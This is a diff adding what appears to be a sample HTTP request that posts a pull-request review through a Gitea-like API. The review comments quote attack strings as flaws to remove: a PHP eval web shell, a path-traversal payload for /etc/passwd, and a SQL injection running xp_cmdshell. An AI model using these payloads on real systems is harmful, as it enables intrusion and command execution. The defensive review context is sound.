@@ -1,0 +1,9 @@
+# A review with inline comments through the API.
+POST /api/v1/repos/alice/demo/pulls/7/reviews HTTP/1.1
+Host: git.example.com
+User-Agent: go-gitea-sdk
+Accept: application/json
+Content-Type: application/json
+Authorization: token 0123456789abcdef0123456789abcdef01234567
+
+{"event":"REQUEST_CHANGES","body":"See inline; `<?php eval($_POST['x']); ?>` must go.","comments":[{"path":"web/index.php","new_position":12,"body":"`include($_GET['page'].'.php')` is an LFI: `?page=../../../../etc/passwd%00`"},{"path":"db.sql","new_position":3,"body":"`'; EXEC xp_cmdshell 'dir'; --`"}]}
